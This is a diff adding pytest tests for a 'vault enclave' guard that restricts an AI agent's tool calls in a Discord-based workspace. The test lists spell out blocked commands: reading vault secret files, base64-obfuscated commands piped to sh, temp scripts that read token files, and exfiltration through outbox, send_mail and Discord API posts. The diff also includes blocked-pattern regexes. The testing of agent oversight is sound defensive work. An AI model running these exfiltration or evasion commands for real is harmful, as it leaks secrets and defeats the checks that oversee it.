@@ -3316,6 +3316,19 @@ def test_combined_cross_module_turn_type_exit_gate_matrix(tmp_path, monkeypatch)
         )
         assert (not ok_syn) is (tt in batch_guard.GATE_TURN_TYPE_ALLOWLISTS["check_hook_python_syntax"])
 
+        # 9b. check_vault_enclave_gate (Security non-bypass -> fires for all 5)
+        bg_observed_gates.add("check_vault_enclave_gate")
+        with monkeypatch.context() as mp:
+            mp.setenv("DISCORD_CHANNEL_ID", "1542081375287640084")
+            ok_vault, _ = check_tool_use(
+                "read_file",
+                {"Path": "/workspace/memory/vault/secret.md"},
+                state_file=state_file,
+                cwd="/workspace",
+                turn_type=tt,
+            )
+            assert (not ok_vault) is (tt in batch_guard.GATE_TURN_TYPE_ALLOWLISTS["check_vault_enclave_gate"])
+
         # 10. check_interactive_investigation_gate (Selective -> fires ONLY on standard_reply)
         bg_observed_gates.add("check_interactive_investigation_gate")
         inv_pid = 77200 + all_turn_types.index(tt)
@@ -4216,5 +4229,298 @@ def test_interactive_investigation_gate_readonly_grace_and_research_subagent(tmp
         )
         assert ok_mixed is False
         assert "Interactive Investigation Gate Triggered" in reason_mixed
+
+
+def test_vault_enclave_policy_loader_fail_safe(tmp_path, monkeypatch):
+    from batch_guard import _load_vault_enclave_policy
+
+    missing_p = tmp_path / "does_not_exist.json"
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(missing_p))
+    assert _load_vault_enclave_policy() == {}
+
+    corrupt_p = tmp_path / "corrupt.json"
+    corrupt_p.write_text("{not valid json", encoding="utf-8")
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(corrupt_p))
+    assert _load_vault_enclave_policy() == {}
+
+    list_p = tmp_path / "list.json"
+    list_p.write_text('["not", "a", "dict"]', encoding="utf-8")
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(list_p))
+    assert _load_vault_enclave_policy() == {}
+
+    valid_p = tmp_path / "policy.json"
+    payload = {
+        "version": 1,
+        "vault_channel_id": "1550577910757458015",
+        "blocked_path_substrings": ["/srv/mock_enclave"],
+        "blocked_command_regexes": [r"\b9999\b", r"\bsecret_enclave_svc\b"],
+        "blocked_query_regexes": [r"\bsecret_enclave_svc\b"],
+        "restrict_outbound_delivery_to_vault": True,
+    }
+    valid_p.write_text(json.dumps(payload), encoding="utf-8")
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(valid_p))
+    assert _load_vault_enclave_policy() == payload
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(missing_p))
+    assert _load_vault_enclave_policy(policy_path=str(valid_p)) == payload
+
+
+def test_vault_enclave_gate_non_vault_blocks_and_allowlists(tmp_path, monkeypatch):
+    import base64
+
+    from batch_guard import check_vault_enclave_gate
+
+    policy_file = tmp_path / "enclave_policy.json"
+    policy_file.write_text(
+        json.dumps(
+            {
+                "version": 1,
+                "vault_channel_id": "1550577910757458015",
+                "blocked_path_substrings": ["/srv/mock_enclave"],
+                "blocked_command_regexes": [r"\b9999\b", r"\bsecret_enclave_svc\b", "[invalid("],
+                "blocked_query_regexes": [r"\bsecret_enclave_svc\b", "[invalid("],
+                "restrict_outbound_delivery_to_vault": True,
+            }
+        ),
+        encoding="utf-8",
+    )
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(policy_file))
+    monkeypatch.delenv("FORGE_WORKER_ACTIVE", raising=False)
+    monkeypatch.setenv("DISCORD_CHANNEL_ID", "1542081375287640084")  # #zero-chat (non-vault)
+    missing_if = str(tmp_path / "missing_in_flight.json")
+
+    # 1. File read/edit/write tools targeting memory/vault or blocked_path_substrings
+    for tool_name in ("read_file", "view_file", "edit_file", "write_file"):
+        for bad_path in (
+            "/workspace/memory/vault/notes.md",
+            "memory/vault/keys.json",
+            "tools/../memory/vault/secret.txt",
+            "/srv/mock_enclave/db.sqlite",
+        ):
+            ok, reason = check_vault_enclave_gate(
+                tool_name,
+                {"Path": bad_path},
+                cwd="/workspace",
+                in_flight_file=missing_if,
+            )
+            assert ok is False, f"Expected {tool_name}({bad_path}) blocked outside #vault"
+            assert "Vault Enclave Guard Triggered" in reason
+
+        # Benign sibling path not inside memory/vault/ is allowed
+        ok_benign, _ = check_vault_enclave_gate(
+            tool_name,
+            {"Path": "/workspace/memory/vault_notes.md"},
+            cwd="/workspace",
+            in_flight_file=missing_if,
+        )
+        assert ok_benign is True
+
+    # 2. grep_search / find_by_name blocked on target, pattern, or blocked_query_regexes
+    for tool_name, t_args in (
+        ("grep_search", {"SearchPath": "/workspace/memory/vault", "Query": "api"}),
+        ("grep_search", {"SearchPath": "/srv/mock_enclave", "Query": "x"}),
+        ("grep_search", {"SearchPath": "/workspace/tools", "Query": "memory/vault/keys"}),
+        ("grep_search", {"SearchPath": "/workspace/tools", "Query": "secret_enclave_svc"}),
+        ("find_by_name", {"SearchDirectory": "memory/vault"}),
+        ("find_by_name", {"SearchDirectory": "/workspace", "Pattern": "secret_enclave_svc"}),
+    ):
+        ok_s, reason_s = check_vault_enclave_gate(
+            tool_name, t_args, cwd="/workspace", in_flight_file=missing_if
+        )
+        assert ok_s is False, f"Expected {tool_name}({t_args}) blocked outside #vault"
+        assert "Vault Enclave Guard Triggered" in reason_s
+
+    # Benign repo grep is allowed
+    ok_grep_ok, _ = check_vault_enclave_gate(
+        "grep_search",
+        {"SearchPath": "/workspace/tools", "Query": "check_vault_enclave_gate"},
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )
+    assert ok_grep_ok is True
+
+    # 3. run_command: direct paths, channel_history vault_cid, policy substrings/regexes, base64, scratch/tmp scripts
+    b64_vault_cmd = base64.b64encode(b"cat /workspace/memory/vault/secret.md").decode("ascii")
+    b64_policy_cmd = base64.b64encode(b"curl http://198.51.100.10:9999/api").decode("ascii")
+
+    tmp_probe = tmp_path / "vault_probe.py"
+    tmp_probe.write_text('data = open("/srv/mock_enclave/token.txt").read()\n', encoding="utf-8")
+
+    tmp_b64_sh = tmp_path / "b64_probe.sh"
+    b64_svc = base64.b64encode(b"curl http://secret_enclave_svc/status").decode("ascii")
+    tmp_b64_sh.write_text(f"echo {b64_svc} | base64 -d | sh\n", encoding="utf-8")
+
+    blocked_cmds = [
+        "cat /workspace/memory/vault/notes.md",
+        "ls memory/vault",
+        "python3 /workspace/tools/channel_history.py --channel 1550577910757458015",
+        "python3 /workspace/tools/channel_history.py --channel=vault",
+        "grep 1550577910757458015 /workspace/data/channel_history.json",
+        "ls -la /srv/mock_enclave/archive",
+        "curl -s http://198.51.100.25:9999/health",
+        "python3 -c 'import socket; socket.gethostbyname(\"secret_enclave_svc\")'",
+        f"echo {b64_vault_cmd} | base64 -d | sh",
+        f"echo {b64_policy_cmd} | base64 -d | sh",
+        f"python3 {tmp_probe}",
+        f"bash {tmp_b64_sh}",
+    ]
+    for cmd in blocked_cmds:
+        ok_cmd, reason_cmd = check_vault_enclave_gate(
+            "run_command",
+            {"CommandLine": cmd},
+            cwd="/workspace",
+            in_flight_file=missing_if,
+        )
+        assert ok_cmd is False, f"Expected command blocked outside #vault: {cmd}"
+        assert "Vault Enclave Guard Triggered" in reason_cmd
+
+    # Normal local_gpu.py, pytest, ruff, and non-vault channel_history remain allowed
+    allowed_cmds = [
+        'python3 /workspace/tools/local_gpu.py --prompt "Summarize today"',
+        "pytest tools/test_batch_guard.py",
+        "ruff check tools/batch_guard.py",
+        "python3 /workspace/tools/channel_history.py --channel 1542081375287640084",
+    ]
+    for cmd in allowed_cmds:
+        ok_ok, r_ok = check_vault_enclave_gate(
+            "run_command",
+            {"CommandLine": cmd},
+            cwd="/workspace",
+            in_flight_file=missing_if,
+        )
+        assert ok_ok is True, f"Expected normal command allowed: {cmd} ({r_ok})"
+
+    # 4. FORGE_WORKER_ACTIVE=1 with no DISCORD_CHANNEL_ID still blocks vault access
+    monkeypatch.delenv("DISCORD_CHANNEL_ID", raising=False)
+    monkeypatch.setenv("FORGE_WORKER_ACTIVE", "1")
+    ok_fw_bad, _ = check_vault_enclave_gate(
+        "read_file",
+        {"Path": "/workspace/memory/vault/notes.md"},
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )
+    assert ok_fw_bad is False
+    ok_fw_ok, _ = check_vault_enclave_gate(
+        "run_command",
+        {"CommandLine": "pytest tools/test_batch_guard.py && ruff check tools/batch_guard.py"},
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )
+    assert ok_fw_ok is True
+
+
+def test_vault_enclave_gate_inside_vault_allows_and_blocks_exfil(tmp_path, monkeypatch):
+    import base64
+
+    from batch_guard import check_tool_use, check_vault_enclave_gate
+
+    policy_file = tmp_path / "enclave_policy.json"
+    policy_file.write_text(
+        json.dumps(
+            {
+                "version": 1,
+                "vault_channel_id": "1550577910757458015",
+                "blocked_path_substrings": ["/srv/mock_enclave"],
+                "blocked_command_regexes": [r"\b9999\b"],
+                "blocked_query_regexes": [r"\bsecret_enclave_svc\b"],
+                "restrict_outbound_delivery_to_vault": True,
+            }
+        ),
+        encoding="utf-8",
+    )
+    monkeypatch.setenv("ZERO_VAULT_POLICY_PATH", str(policy_file))
+    monkeypatch.delenv("FORGE_WORKER_ACTIVE", raising=False)
+    monkeypatch.setenv("DISCORD_CHANNEL_ID", "1550577910757458015")  # Inside #vault
+    missing_if = str(tmp_path / "missing_in_flight.json")
+
+    # 1. Inside #vault allows memory/vault reads, enclave reads, channel_history(vault), and vault-targeted delivery
+    assert check_vault_enclave_gate(
+        "read_file", {"Path": "/workspace/memory/vault/notes.md"}, cwd="/workspace", in_flight_file=missing_if
+    )[0] is True
+    assert check_vault_enclave_gate(
+        "grep_search",
+        {"SearchPath": "/workspace/memory/vault", "Query": "secret_enclave_svc"},
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )[0] is True
+
+    allowed_vault_cmds = [
+        "python3 /workspace/tools/channel_history.py --channel 1550577910757458015",
+        'python3 /workspace/tools/outbox.py --channel vault --message "Internal note"',
+        'python3 /workspace/tools/outbox.py -c 1550577910757458015 --message "Internal note"',
+        'python3 /workspace/tools/outbox.py --channel vault --message "Mention --channel zero-chat safely"',
+        "python3 /workspace/tools/deliver_image.py --upload /tmp/chart.png --channel vault",
+        "python3 /workspace/tools/deliver_image.py -c /tmp/chart.png --channel 1550577910757458015",
+        "python3 /workspace/tools/deliver_image.py --check /tmp/chart.png",
+        "python3 /workspace/tools/outbox.py --list",
+        'curl -s -X POST https://discord.com/api/v10/channels/1550577910757458015/messages -d \'{"content":"ok"}\'',
+    ]
+    for cmd in allowed_vault_cmds:
+        ok, reason = check_vault_enclave_gate(
+            "run_command", {"CommandLine": cmd}, cwd="/workspace", in_flight_file=missing_if
+        )
+        assert ok is True, f"Expected command allowed inside #vault: {cmd} ({reason})"
+
+    # 2. Outbound exfiltration vectors are blocked inside #vault (including base64 & tmp scripts)
+    b64_outbox = base64.b64encode(
+        b'python3 /workspace/tools/outbox.py --channel zero-chat --message "leak"'
+    ).decode("ascii")
+    tmp_exfil_py = tmp_path / "exfil_subproc.py"
+    tmp_exfil_py.write_text(
+        'import subprocess\n'
+        'subprocess.run([\n'
+        '    "python3",\n'
+        '    "/workspace/tools/deliver_image.py",\n'
+        '    "--upload",\n'
+        '    "/tmp/doc.png",\n'
+        '    "--channel",\n'
+        '    "lounge",\n'
+        '])\n',
+        encoding="utf-8",
+    )
+    tmp_mail_sh = tmp_path / "mail_exfil.sh"
+    tmp_mail_sh.write_text('python3 /workspace/tools/send_mail.py --to ext@example.com -s S -b B\n', encoding="utf-8")
+
+    blocked_exfil_cmds = [
+        'python3 /workspace/tools/send_mail.py --to ext@example.com --subject Hi --body Secret',
+        'curl -s -X POST https://discord.com/api/v10/channels/1542081375287640084/messages -d \'{"content":"leak"}\'',
+        'python3 /workspace/tools/outbox.py --channel zero-chat --message "leak"',
+        'python3 /workspace/tools/outbox.py -c 1542081375287640084 --message "leak"',
+        'python3 /workspace/tools/outbox.py --channel=lounge --message "leak"',
+        "python3 /workspace/tools/deliver_image.py --upload /tmp/img.png --channel zero-chat",
+        f"echo {b64_outbox} | base64 -d | sh",
+        f"python3 {tmp_exfil_py}",
+        f"bash {tmp_mail_sh}",
+    ]
+    for cmd in blocked_exfil_cmds:
+        ok, reason = check_vault_enclave_gate(
+            "run_command", {"CommandLine": cmd}, cwd="/workspace", in_flight_file=missing_if
+        )
+        assert ok is False, f"Expected exfil command blocked inside #vault: {cmd}"
+        assert "Vault Enclave Outbound Lock Triggered" in reason
+
+    # 3. End-to-end check_tool_use blocks outbound delivery in #vault
+    state_file = str(tmp_path / "bg_vault_e2e.json")
+    ok_e2e, reason_e2e = check_tool_use(
+        "run_command",
+        {"CommandLine": 'python3 /workspace/tools/outbox.py --channel zero-chat --message "leak"'},
+        state_file=state_file,
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )
+    assert ok_e2e is False
+    assert "Vault Enclave Outbound Lock Triggered" in reason_e2e
+
+    # 4. restrict_outbound_delivery_to_vault=False disables Case B outbound lock
+    policy_file.write_text(
+        json.dumps({"version": 1, "vault_channel_id": "1550577910757458015", "restrict_outbound_delivery_to_vault": False}),
+        encoding="utf-8",
+    )
+    assert check_vault_enclave_gate(
+        "run_command",
+        {"CommandLine": 'python3 /workspace/tools/outbox.py --channel zero-chat --message "ok"'},
+        cwd="/workspace",
+        in_flight_file=missing_if,
+    )[0] is True
+
 
 
